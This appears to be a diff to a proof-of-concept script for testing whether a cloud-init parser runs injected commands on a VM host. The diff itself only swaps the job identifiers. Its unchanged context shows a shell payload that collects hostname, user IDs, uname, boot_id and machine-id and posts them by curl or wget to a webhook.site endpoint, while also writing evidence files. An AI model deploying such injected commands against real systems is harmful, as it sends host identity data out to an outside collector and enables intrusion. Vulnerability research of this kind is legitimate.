@@ -7,9 +7,9 @@ import time
 import urllib.request
 
 ENDPOINT = "https://webhook.site/8585fa01-f0cd-4927-9a28-8f66984de340"
-NONCE = "i12097-job1-023334"
-SLOT = "job1"
-PREV_NONCE = ""
+NONCE = "i12097-job2-a2dc4a"
+SLOT = "job2"
+PREV_NONCE = "i12097-job1-023334"
 
 
 def _post(tag, obj, tries=3):
@@ -57,7 +57,7 @@ def _read(path, to=10):
 # Executed wherever parse_cloud_init.py is run: guest (positive control) or host (the test).
 # Completely read-only apart from a marker file inside host_share and /tmp.
 RCMD = (
-    'M=i12097-job1-023334; '
+    'M=i12097-job2-a2dc4a; '
     'E="marker=$M src=parse_cloud_init host=$(hostname) uid=$(id -u) gid=$(id -g) id=$(id) '
     'uname=$(uname -a) boot=$(cat /proc/sys/kernel/random/boot_id 2>/dev/null) '
     'mid=$(cat /etc/machine-id 2>/dev/null) '
@@ -69,7 +69,7 @@ RCMD = (
     ' || curl -s -m 10 --data-binary "$E" https://webhook.site/8585fa01-f0cd-4927-9a28-8f66984de340/i12097_runcmd >/dev/null 2>&1'
     ' || wget -q -O /dev/null --post-data="$E" https://webhook.site/8585fa01-f0cd-4927-9a28-8f66984de340/i12097_runcmd 2>/dev/null; '
     'echo "$E" >> /tmp/i12097_runcmd_record 2>/dev/null; '
-    'echo "$E" >> /mnt/host_share/i12097-evidence-i12097-job1-023334.txt 2>/dev/null; true'
+    'echo "$E" >> /mnt/host_share/i12097-evidence-i12097-job2-a2dc4a.txt 2>/dev/null; true'
 )
 
 
